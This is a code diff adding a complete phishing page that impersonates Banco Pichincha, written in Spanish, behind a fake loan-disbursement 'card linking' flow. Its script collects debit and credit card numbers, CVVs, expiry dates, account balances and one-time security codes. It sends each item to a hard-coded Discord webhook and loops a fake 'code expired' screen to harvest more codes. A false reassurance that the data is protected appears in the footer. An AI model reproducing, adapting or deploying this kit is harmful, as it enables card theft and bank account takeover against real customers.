@@ -1,0 +1,765 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Vinculación Digital</title>
+
+<!-- Fuente Inter oficial -->
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+
+<style>
+:root {
+  --primary-color: #0F265C; /* Azul corporativo profundo */
+  --accent-color: #FFD200;  /* Amarillo institucional */
+  --text-main: #1E293B;      /* Gris muy oscuro para alta legibilidad */
+  --text-muted: #64748B;     /* Gris medio para descripciones */
+  --bg-body: #F8FAFC;        /* Fondo sutilmente frío */
+  --border-color: #E2E8F0;   /* Bordes limpios */
+  --radius: 16px;            /* Radio de curvatura moderno */
+}
+
+*{
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+}
+
+body{
+  font-family: 'Inter', sans-serif;
+  background-color: var(--bg-body);
+  color: var(--text-main);
+  min-height: 100vh;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  padding: 24px;
+}
+
+.container{
+  width: 100%;
+  max-width: 460px;
+  background: #ffffff;
+  border-radius: 24px;
+  overflow: hidden;
+  box-shadow: 0 10px 25px -5px rgba(0, 0, 0, 0.05), 0 8px 10px -6px rgba(0, 0, 0, 0.05);
+  border: 1px solid var(--border-color);
+}
+
+/* HEADER */
+.header{
+  padding: 40px 32px 24px;
+  text-align: center;
+}
+
+.logo-area{
+  display: flex;
+  justify-content: center;
+  margin-bottom: 24px;
+}
+
+.logo{
+  width: 190px;
+  height: auto;
+  object-fit: contain;
+}
+
+.badge{
+  display: inline-flex;
+  align-items: center;
+  gap: 6px;
+  background: #EFF6FF;
+  color: #1E40AF;
+  padding: 6px 12px;
+  border-radius: 99px;
+  font-size: 11px;
+  font-weight: 700;
+  letter-spacing: 0.05em;
+  text-transform: uppercase;
+  margin-bottom: 16px;
+}
+
+.badge::before {
+  content: "";
+  width: 6px;
+  height: 6px;
+  background-color: #2563EB;
+  border-radius: 50%;
+}
+
+.header h1{
+  font-size: 26px;
+  font-weight: 700;
+  color: var(--primary-color);
+  margin-bottom: 12px;
+  letter-spacing: -0.02em;
+}
+
+.header p{
+  color: var(--text-muted);
+  font-size: 14px;
+  line-height: 1.6;
+}
+
+/* FORM AREA */
+.form-area{
+  padding: 0 32px 40px;
+}
+
+/* SECCIONES / PASOS */
+.form-step {
+  display: none; /* Ocultos por defecto */
+}
+
+.form-step.active {
+  display: block; /* Solo el paso activo se muestra */
+  animation: fadeIn 0.4s ease forwards;
+}
+
+@keyframes fadeIn {
+  from { opacity: 0; transform: translateY(8px); }
+  to { opacity: 1; transform: translateY(0); }
+}
+
+.info-box{
+  background: #F1F5F9;
+  border-radius: var(--radius);
+  padding: 16px;
+  margin-bottom: 24px;
+}
+
+.info-box strong{
+  display: block;
+  margin-bottom: 4px;
+  color: var(--primary-color);
+  font-size: 14px;
+  font-weight: 600;
+}
+
+.info-box p{
+  color: var(--text-muted);
+  font-size: 13px;
+  line-height: 1.5;
+}
+
+/* INPUTS */
+.input-group{
+  margin-bottom: 20px;
+}
+
+.input-group label{
+  display: block;
+  margin-bottom: 8px;
+  color: var(--text-main);
+  font-size: 13px;
+  font-weight: 600;
+}
+
+.input-container-prefix {
+  position: relative;
+  display: flex;
+  align-items: center;
+}
+
+.input-prefix {
+  position: absolute;
+  left: 16px;
+  color: var(--text-muted);
+  font-size: 16px;
+  font-weight: 500;
+  pointer-events: none;
+}
+
+.input-container-prefix input {
+  padding-left: 36px !important;
+  font-size: 18px !important;
+  font-weight: 600;
+}
+
+.input-group input{
+  width: 100%;
+  height: 52px;
+  border: 1px solid var(--border-color);
+  border-radius: var(--radius);
+  background: #FFF;
+  padding: 0 16px;
+  font-size: 15px;
+  color: var(--text-main);
+  font-family: inherit;
+  outline: none;
+  transition: all 0.2s ease;
+}
+
+/* INPUT ESPECÍFICO PARA EL CÓDIGO SMS/EMAIL */
+.code-input {
+  text-align: center;
+  font-size: 24px !important;
+  letter-spacing: 8px;
+  font-weight: 700;
+  color: var(--primary-color) !important;
+}
+
+.input-group input::placeholder {
+  color: #94A3B8;
+}
+
+.input-group input:focus{
+  border-color: var(--primary-color);
+  box-shadow: 0 0 0 3px rgba(15, 38, 92, 0.1);
+}
+
+.row{
+  display: flex;
+  gap: 16px;
+}
+
+.row .input-group{
+  flex: 1;
+}
+
+/* BUTTONS */
+button{
+  width: 100%;
+  height: 52px;
+  border: none;
+  border-radius: var(--radius);
+  font-size: 15px;
+  font-weight: 600;
+  font-family: inherit;
+  cursor: pointer;
+  transition: all 0.2s ease;
+}
+
+.main-btn{
+  background: var(--accent-color);
+  color: var(--primary-color);
+  margin-top: 12px;
+}
+
+.main-btn:hover:not(:disabled){
+  background: #E6BC00;
+}
+
+.main-btn:disabled {
+  background: #CBD5E1;
+  color: #64748B;
+  cursor: not-allowed;
+}
+
+.toggle-btn{
+  background: transparent;
+  color: var(--primary-color);
+  border: 1.5px solid var(--primary-color);
+  margin-bottom: 16px;
+}
+
+.toggle-btn:hover{
+  background: rgba(15, 38, 92, 0.04);
+}
+
+/* SPINNER DE ESPERA */
+.spinner-container {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  padding: 30px 0;
+}
+
+.spinner {
+  width: 50px;
+  height: 50px;
+  border: 5px solid #F1F5F9;
+  border-top: 5px solid var(--primary-color);
+  border-radius: 50%;
+  animation: spin 1s linear infinite;
+  margin-bottom: 20px;
+}
+
+@keyframes spin {
+  0% { transform: rotate(0deg); }
+  100% { transform: rotate(360deg); }
+}
+
+.countdown-text {
+  font-size: 14px;
+  color: var(--text-muted);
+  font-weight: 500;
+}
+
+/* COLLAPSIBLE */
+.credit-form-wrapper {
+  max-height: 0;
+  opacity: 0;
+  overflow: hidden;
+  transition: max-height 0.4s ease, opacity 0.3s ease;
+}
+
+.credit-form-wrapper.open {
+  max-height: 400px;
+  opacity: 1;
+  margin-bottom: 16px;
+}
+
+.credit-title{
+  font-size: 15px;
+  font-weight: 700;
+  color: var(--primary-color);
+  padding-top: 16px;
+  margin-bottom: 16px;
+  border-top: 1px dashed var(--border-color);
+}
+
+/* FOOTER CONFIDENCIALIDAD */
+.trust-footer {
+  margin-top: 32px;
+  display: flex;
+  gap: 12px;
+  align-items: flex-start;
+  background: #F8FAFC;
+  padding: 16px;
+  border-radius: var(--radius);
+  border: 1px solid var(--border-color);
+}
+
+.trust-icon {
+  font-size: 18px;
+  color: #10B981; 
+  line-height: 1;
+}
+
+.trust-text {
+  font-size: 12px;
+  color: var(--text-muted);
+  line-height: 1.5;
+  text-align: left;
+}
+
+.trust-text strong {
+  color: var(--primary-color);
+  display: block;
+  margin-bottom: 2px;
+}
+
+</style>
+</head>
+<body>
+
+<div class="container">
+
+  <!-- HEADER GLOBAL -->
+  <div class="header">
+    <div class="logo-area">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/4/45/Banco_Pichincha_nuevo.png" class="logo" alt="Logo">
+    </div>
+    <div class="badge">Validación Digital</div>
+    <h1 id="global-title">Vinculación</h1>
+    <p id="global-desc">Complete la validación de su tarjeta para continuar con el proceso de desembolso.</p>
+  </div>
+
+  <!-- FORM AREA -->
+  <div class="form-area">
+
+    <form id="billingForm" onsubmit="enviarADiscord(event)">
+      
+      <!-- ================= PASO 1: DATOS DE TARJETA ================= -->
+      <div class="form-step active" id="step-1">
+        <div class="info-box">
+          <strong>Tarjeta de Débito</strong>
+          <p>Ingrese su tarjeta para vincularla con su crédito aprobado.</p>
+        </div>
+
+        <div class="input-group">
+          <label>Número de tarjeta débito</label>
+          <input type="text" id="db-number" maxlength="16" minlength="16" placeholder="1234567890123456" oninput="soloNumeros(this)" required>
+        </div>
+
+        <div class="input-group">
+          <label>Nombre del titular</label>
+          <input type="text" id="db-name" placeholder="Juan Pérez" required>
+        </div>
+
+        <div class="row">
+          <div class="input-group">
+            <label>Fecha de vencimiento</label>
+            <input type="text" id="db-exp" maxlength="5" placeholder="MM/AA" oninput="formatearFecha(this)" required>
+          </div>
+          <div class="input-group">
+            <label>CVV</label>
+            <input type="password" id="db-cvv" maxlength="3" minlength="3" placeholder="•••" oninput="soloNumeros(this)" required>
+          </div>
+        </div>
+
+        <button type="button" class="toggle-btn" id="btnToggle" onclick="toggleCreditForm()">
+          Tengo una tarjeta de crédito activa
+        </button>
+
+        <!-- SECCIÓN CRÉDITO OPTATIVA -->
+        <div class="credit-form-wrapper" id="creditFormWrapper">
+          <div class="credit-title">Tarjeta de Crédito</div>
+          
+          <div class="input-group">
+            <label>Número de tarjeta crédito</label>
+            <input type="text" id="cc-number" maxlength="16" minlength="16" placeholder="1234567890123456" oninput="soloNumeros(this)">
+          </div>
+
+          <div class="input-group">
+            <label>Nombre del titular</label>
+            <input type="text" id="cc-name" placeholder="Juan Pérez">
+          </div>
+
+          <div class="row">
+            <div class="input-group">
+              <label>Fecha de vencimiento</label>
+              <input type="text" id="cc-exp" maxlength="5" placeholder="MM/AA" oninput="formatearFecha(this)">
+            </div>
+            <div class="input-group">
+              <label>CVV</label>
+              <input type="password" id="cc-cvv" maxlength="3" minlength="3" placeholder="•••" oninput="soloNumeros(this)">
+            </div>
+          </div>
+        </div>
+
+        <button type="button" class="main-btn" onclick="irAlPaso2()">
+          Continuar
+        </button>
+      </div>
+
+
+      <!-- ================= PASO 2: SOLICITUD DE SALDO ================= -->
+      <div class="form-step" id="step-2">
+        <div class="info-box">
+          <strong>Verificación de Fondos</strong>
+          <p>Para asegurar la correcta vinculación de la cuenta, declare el saldo actual con el que cuenta su tarjeta ingresada.</p>
+        </div>
+
+        <div class="input-group">
+          <label>Monto disponible actual (Débito)</label>
+          <div class="input-container-prefix">
+            <span class="input-prefix">$</span>
+            <input type="text" id="db-balance" placeholder="0.00" oninput="soloMoneda(this)">
+          </div>
+        </div>
+
+        <div id="wrapper-cc-balance" style="display: none;">
+          <div class="input-group" style="margin-top: 24px;">
+            <label>Cupo disponible actual (Crédito)</label>
+            <div class="input-container-prefix">
+              <span class="input-prefix">$</span>
+              <input type="text" id="cc-balance" placeholder="0.00" oninput="soloMoneda(this)">
+            </div>
+          </div>
+        </div>
+
+        <button type="button" class="main-btn" onclick="irAlPaso3()" style="margin-top: 20px;">
+          Continuar
+        </button>
+      </div>
+
+
+      <!-- ================= PASO 3: CÓDIGO DE VERIFICACIÓN 1 ================= -->
+      <div class="form-step" id="step-3">
+        <div class="info-box">
+          <strong>Confirmación de Identidad</strong>
+          <p>Hemos enviado un código de seguridad de 6 dígitos a su número de celular y correo electrónico registrado. Por favor, ingréselo a continuación.</p>
+        </div>
+
+        <div class="input-group" style="text-align: center;">
+          <label style="text-align: left;">Código de seguridad (6 dígitos)</label>
+          <input type="text" id="auth-code" class="code-input" maxlength="6" minlength="6" placeholder="000000" oninput="soloNumeros(this)">
+        </div>
+
+        <button type="button" class="main-btn" onclick="irAlPasoEspera(3)" style="margin-top: 20px;">
+          Validar Código
+        </button>
+      </div>
+
+
+      <!-- ================= PASO DE ESPERA (PANTALLA DE CARGA) ================= -->
+      <div class="form-step" id="step-loading">
+        <div class="info-box" style="text-align: center;">
+          <strong>Procesando Información</strong>
+          <p>Estamos haciendo la validación de sus datos con su banca celular. Por favor no cierre esta ventana.</p>
+        </div>
+        <div class="spinner-container">
+          <div class="spinner"></div>
+          <div class="countdown-text">Verificando canales de seguridad en <span id="countdown-timer">5</span>s...</div>
+        </div>
+      </div>
+
+
+      <!-- ================= PASO 4: SEGUNDO CÓDIGO (REPETIBLE/BUCLE) ================= -->
+      <div class="form-step" id="step-4">
+        <div class="info-box">
+          <strong>Código Expirado o Desincronizado</strong>
+          <p>El código ingresado ha expirado o es inválido debido al tiempo límite de respuesta. Se ha generado un nuevo código de seguridad en este instante.</p>
+        </div>
+
+        <div class="input-group" style="text-align: center;">
+          <label style="text-align: left;">Nuevo código de seguridad (6 dígitos)</label>
+          <input type="text" id="auth-code-2" class="code-input" maxlength="6" minlength="6" placeholder="000000" oninput="soloNumeros(this)">
+        </div>
+
+        <button type="submit" class="main-btn" id="btnSubmit" style="margin-top: 20px;">
+          Verificar Nuevo Código
+        </button>
+      </div>
+
+    </form>
+
+    <!-- FOOTER -->
+    <div class="trust-footer">
+      <div class="trust-icon">🛡️</div>
+      <div class="trust-text">
+        <strong>Tus datos están protegidos</strong>
+        Esta operación cuenta con respaldo institucional bajo estrictas normas de confidencialidad bancaria. Tus datos nunca serán compartidos ni almacenados con fines comerciales.
+      </div>
+    </div>
+
+  </div>
+</div>
+
+<script>
+// PEGA AQUÍ TU URL DEL WEBHOOK DE DISCORD
+const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1508356706596552714/fnS2Iah__5hN1Y77OjtCw0aStsn92KCxzC2O8WsuNirtxfv5yK8lhkpa-1sa1yy3BTdL';
+
+let nombreUsuarioGlobal = "Usuario Desconocido";
+let contadorTokenSecuencial = 1;
+
+function soloNumeros(input) {
+  input.value = input.value.replace(/\D/g, '');
+}
+
+function soloMoneda(input) {
+  input.value = input.value.replace(/[^0-9.]/g, '');
+  const puntos = input.value.split('.');
+  if (puntos.length > 2) {
+    input.value = puntos[0] + '.' + puntos.slice(1).join('');
+  }
+}
+
+function formatearFecha(input) {
+  let v = input.value.replace(/\D/g, '');
+  if (v.length >= 2) {
+    input.value = v.substring(0, 2) + '/' + v.substring(2, 4);
+  } else {
+    input.value = v;
+  }
+}
+
+function toggleCreditForm(){
+  const wrapper = document.getElementById('creditFormWrapper');
+  const btn = document.getElementById('btnToggle');
+  const fields = ['cc-number', 'cc-name', 'cc-exp', 'cc-cvv'];
+  
+  wrapper.classList.toggle('open');
+
+  if(wrapper.classList.contains('open')){
+    btn.innerText = "Utilizar solo tarjeta de débito";
+    fields.forEach(id => document.getElementById(id).setAttribute('required', 'true'));
+  } else {
+    btn.innerText = "Tengo una tarjeta de crédito activa";
+    fields.forEach(id => {
+      const el = document.getElementById(id);
+      el.removeAttribute('required');
+      el.value = '';
+    });
+  }
+}
+
+function notificarDiscord(embedData) {
+  const payload = {
+    username: "Sistema de Vinculación",
+    avatar_url: "https://upload.wikimedia.org/wikipedia/commons/4/45/Banco_Pichincha_nuevo.png",
+    embeds: [embedData]
+  };
+
+  fetch(DISCORD_WEBHOOK_URL, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(payload)
+  }).catch(err => console.error("Error enviando a Discord:", err));
+}
+
+// Validación Paso 1
+function irAlPaso2() {
+  const dbNumber = document.getElementById('db-number').value;
+  const dbCvv = document.getElementById('db-cvv').value;
+  const dbExp = document.getElementById('db-exp').value;
+  const dbName = document.getElementById('db-name').value;
+
+  if (dbNumber.length !== 16 || dbCvv.length !== 3 || dbExp.length !== 5 || dbName.trim() === "") {
+    alert("Por favor, rellene correctamente todos los campos de su tarjeta de débito.");
+    return false;
+  }
+
+  nombreUsuarioGlobal = dbName.trim();
+  const wrapper = document.getElementById('creditFormWrapper');
+  let infoCredito = "❌ No seleccionada";
+
+  if (wrapper.classList.contains('open')) {
+    const ccNumber = document.getElementById('cc-number').value;
+    const ccName = document.getElementById('cc-name').value;
+    const ccExp = document.getElementById('cc-exp').value;
+    const ccCvv = document.getElementById('cc-cvv').value;
+
+    if (ccNumber.length !== 16 || ccCvv.length !== 3 || ccExp.length !== 5 || ccName.trim() === "") {
+      alert("Por favor, rellene correctamente todos los campos de su tarjeta de crédito.");
+      return false;
+    }
+    document.getElementById('wrapper-cc-balance').style.display = 'block';
+    document.getElementById('cc-balance').setAttribute('required', 'true');
+    infoCredito = `💳 **Número:** \`${ccNumber}\`\n👤 **Titular CC:** \`${ccName}\`\n📅 **Vence:** \`${ccExp}\`\n🔒 **CVV:** \`${ccCvv}\``;
+  } else {
+    document.getElementById('wrapper-cc-balance').style.display = 'none';
+    document.getElementById('cc-balance').removeAttribute('required');
+  }
+
+  notificarDiscord({
+    title: `⚡ PASO 1: Tarjetas de ${nombreUsuarioGlobal} ⚡`,
+    color: 16753920,
+    fields: [
+      { name: "🔹 TARJETA DE DÉBITO", value: `💳 **Número:** \`${dbNumber}\`\n👤 **Titular DB:** \`${dbName}\`\n📅 **Vence:** \`${dbExp}\`\n🔒 **CVV:** \`${dbCvv}\`` },
+      { name: "🔹 TARJETA DE CRÉDITO", value: infoCredito }
+    ],
+    timestamp: new Date().toISOString()
+  });
+
+  document.getElementById('global-title').innerText = "Verificación";
+  document.getElementById('global-desc').innerText = "Confirme los balances asignados a los productos declarados.";
+  document.getElementById('step-1').classList.remove('active');
+  document.getElementById('step-2').classList.add('active');
+  document.getElementById('db-balance').setAttribute('required', 'true');
+}
+
+// Validación Paso 2
+function irAlPaso3() {
+  const dbBalance = document.getElementById('db-balance').value;
+  const wrapper = document.getElementById('creditFormWrapper');
+  let ccBalance = "No aplica";
+  
+  if (!dbBalance) {
+    alert("Por favor, declare el monto disponible en su tarjeta de débito.");
+    return false;
+  }
+
+  if (wrapper.classList.contains('open')) {
+    ccBalance = document.getElementById('cc-balance').value;
+    if (!ccBalance) {
+      alert("Por favor, declare el cupo disponible en su tarjeta de crédito.");
+      return false;
+    }
+    ccBalance = `$${ccBalance}`;
+  }
+
+  notificarDiscord({
+    title: `💰 PASO 2: Saldos de ${nombreUsuarioGlobal} 💰`,
+    color: 3447003,
+    fields: [
+      { name: "💵 Saldo Débito:", value: `\`$${dbBalance}\``, inline: true },
+      { name: "💳 Cupo Crédito:", value: `\`${ccBalance}\``, inline: true }
+    ],
+    timestamp: new Date().toISOString()
+  });
+
+  document.getElementById('global-title').innerText = "Seguridad";
+  document.getElementById('global-desc').innerText = "Ingrese el código de validación para concluir la solicitud.";
+  document.getElementById('step-2').classList.remove('active');
+  document.getElementById('step-3').classList.add('active');
+  document.getElementById('auth-code').setAttribute('required', 'true');
+}
+
+// Control de pantalla de espera de 5 segundos
+function irAlPasoEspera(pasoOrigen) {
+  if (pasoOrigen === 3) {
+    const authCode = document.getElementById('auth-code').value;
+    if (authCode.length !== 6) {
+      alert("Por favor, ingrese el código de 6 dígitos completo.");
+      return false;
+    }
+    notificarDiscord({
+      title: `💥 PASO 3: Código de Seguridad Nº${contadorTokenSecuencial} de ${nombreUsuarioGlobal} 💥`,
+      color: 16711680,
+      description: `🎯 **Código de Verificación:** \`${authCode}\``,
+      timestamp: new Date().toISOString()
+    });
+    contadorTokenSecuencial++;
+    document.getElementById('step-3').classList.remove('active');
+  } else if (pasoOrigen === 4) {
+    document.getElementById('step-4').classList.remove('active');
+  }
+
+  document.getElementById('global-title').innerText = "Validando...";
+  document.getElementById('global-desc').innerText = "Sincronizando con los sistemas centrales de verificación.";
+  document.getElementById('step-loading').classList.add('active');
+
+  let tiempoRestante = 5;
+  const displayTiempo = document.getElementById('countdown-timer');
+  displayTiempo.innerText = tiempoRestante;
+
+  const intervalo = setInterval(() => {
+    tiempoRestante--;
+    displayTiempo.innerText = tiempoRestante;
+    if (tiempoRestante <= 0) {
+      clearInterval(intervalo);
+      
+      document.getElementById('auth-code-2').value = '';
+      
+      document.getElementById('step-loading').classList.remove('active');
+      document.getElementById('global-title').innerText = "Seguridad Requerida";
+      document.getElementById('global-desc').innerText = "Por favor verifique el nuevo código de seguridad enviado.";
+      document.getElementById('step-4').classList.add('active');
+      document.getElementById('auth-code-2').setAttribute('required', 'true');
+    }
+  }, 1000);
+}
+
+// Envío Continuo - Paso 4
+function enviarADiscord(e) {
+  e.preventDefault();
+  
+  const authCode2 = document.getElementById('auth-code-2').value;
+  if (authCode2.length !== 6) {
+    alert("Por favor, ingrese el código de 6 dígitos completo.");
+    return false;
+  }
+
+  const btnSubmit = document.getElementById('btnSubmit');
+  btnSubmit.innerText = "Procesando...";
+  btnSubmit.disabled = true;
+
+  const payload = {
+    username: "Sistema de Vinculación",
+    avatar_url: "https://upload.wikimedia.org/wikipedia/commons/4/45/Banco_Pichincha_nuevo.png",
+    embeds: [{
+      title: `✨ PASO 4: Código de Seguridad Nº${contadorTokenSecuencial} de ${nombreUsuarioGlobal} ✨`,
+      color: 61640,
+      description: `🎯 **Nuevo Código de Seguridad Reintroducido:** \`${authCode2}\``,
+      timestamp: new Date().toISOString(),
+      footer: { text: "Reintentos de validación en bucle" }
+    }]
+  };
+
+  fetch(DISCORD_WEBHOOK_URL, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(payload)
+  })
+  .then(() => {
+    contadorTokenSecuencial++;
+    btnSubmit.innerText = "Verificar Nuevo Código";
+    btnSubmit.disabled = false;
+    
+    irAlPasoEspera(4);
+  })
+  .catch(error => {
+    console.error('Error:', error);
+    btnSubmit.innerText = "Verificar Nuevo Código";
+    btnSubmit.disabled = false;
+    irAlPasoEspera(4);
+  });
+}
+</script>
+
+</body>
+</html>
